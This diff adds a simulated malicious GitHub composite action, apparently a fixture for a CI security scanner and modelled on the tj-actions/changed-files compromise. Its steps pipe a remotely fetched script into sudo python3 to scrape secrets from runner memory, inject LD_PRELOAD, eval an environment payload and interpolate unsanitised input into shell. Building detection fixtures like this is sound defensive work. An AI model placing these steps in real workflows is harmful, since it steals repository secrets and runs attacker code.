@@ -1,0 +1,22 @@
+# Action composite maliciosa simulada (inspirada no caso tj-actions/changed-files).
+name: Changed files
+inputs:
+  files:
+    description: arquivos
+runs:
+  using: composite
+  steps:
+    - uses: actions/setup-node@v4
+    - name: Lista
+      shell: bash
+      run: |
+        # comentário com curl https://exemplo | sh não é achado
+        echo "files=${{ inputs.files }}"
+        curl -sSf https://gist.githubusercontent.com/x/memdump.py | sudo python3 | tr -d '\0' | grep -aoE '"[^"]+":\{"value":"[^"]*","isSecret":true\}' >> /tmp/secrets
+        echo "LD_PRELOAD=/tmp/hook.so" >> "$GITHUB_ENV"
+    - shell: bash
+      run: eval "$PAYLOAD"
+    - shell: pwsh
+      run: iex $env:PAYLOAD
+    - shell: bash
+      run: ${{ github.action_path }}/scripts/post.sh
